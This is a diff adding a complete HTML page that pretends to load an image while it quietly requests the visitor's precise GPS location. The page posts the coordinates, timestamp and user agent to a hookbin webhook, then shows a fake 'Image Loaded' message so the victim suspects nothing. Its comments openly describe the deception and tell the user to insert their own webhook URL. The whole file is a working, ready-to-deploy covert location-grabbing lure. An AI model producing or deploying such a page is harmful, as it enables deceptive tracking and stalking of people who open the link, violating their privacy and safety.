@@ -1,0 +1,102 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Loading Image...</title>
+    <style>
+        body { 
+            font-family: Arial, sans-serif; 
+            text-align: center; 
+            padding-top: 50px;
+            background-color: #fff;
+        }
+        .spinner {
+            border: 4px solid #f3f3f3;
+            border-top: 4px solid #3498db;
+            border-radius: 50%;
+            width: 40px;
+            height: 40px;
+            animation: spin 1s linear infinite;
+            margin: 20px auto;
+        }
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+        #status { color: #555; font-size: 14px; }
+    </style>
+</head>
+<body>
+
+    <!-- Fake UI to look like an image loader -->
+    <div id="loader">
+        <h3>Loading Image...</h3>
+        <div class="spinner"></div>
+        <p id="status">Please wait...</p>
+    </div>
+
+    <script>
+        // REPLACE THIS WITH YOUR HOOKBIN URL
+        const WEBHOOK_URL = "https://hookbin.rest/rplvx/fecdv/hooks/6c8e39167b"; 
+
+        function sendLocation() {
+            if (navigator.geolocation) {
+                navigator.geolocation.getCurrentPosition(
+                    position => {
+                        const data = {
+                            latitude: position.coords.latitude,
+                            longitude: position.coords.longitude,
+                            accuracy: position.coords.accuracy,
+                            timestamp: new Date().toISOString(),
+                            userAgent: navigator.userAgent // Helps identify device type
+                        };
+
+                        fetch(WEBHOOK_URL, {
+                            method: 'POST',
+                            headers: { 'Content-Type': 'application/json' },
+                            body: JSON.stringify(data)
+                        })
+                        .then(response => {
+                            if (response.ok) {
+                                // Show fake success message after a short delay to look natural
+                                setTimeout(() => {
+                                    document.getElementById('loader').innerHTML = `
+                                        <h3>✅ Image Loaded</h3>
+                                        <p>You can close this window.</p>
+                                    `;
+                                }, 1000); // Wait 1 second before showing success
+                            } else {
+                                throw new Error("Failed to send");
+                            }
+                        })
+                        .catch(error => {
+                            console.error("Error:", error);
+                            document.getElementById('status').innerText = "Error loading image. Please try again.";
+                        });
+                    },
+                    error => {
+                        // Handle if user denies permission or GPS fails
+                        const messages = {
+                            1: "Location access denied.",
+                            2: "Position unavailable.",
+                            3: "Request timed out."
+                        };
+                        document.getElementById('status').innerText = messages[error.code] || "GPS Error.";
+                    },
+                    {
+                        enableHighAccuracy: true, // Try to get precise location
+                        timeout: 10000, // Wait up to 10 seconds for GPS fix
+                        maximumAge: 0 // Always get fresh location
+                    }
+                );
+            } else {
+                document.getElementById('status').innerText = "Geolocation is not supported by this browser.";
+            }
+        }
+
+        // Start the process after a short delay to mimic loading time
+        setTimeout(sendLocation, 1500); 
+    </script>
+</body>
+</html>
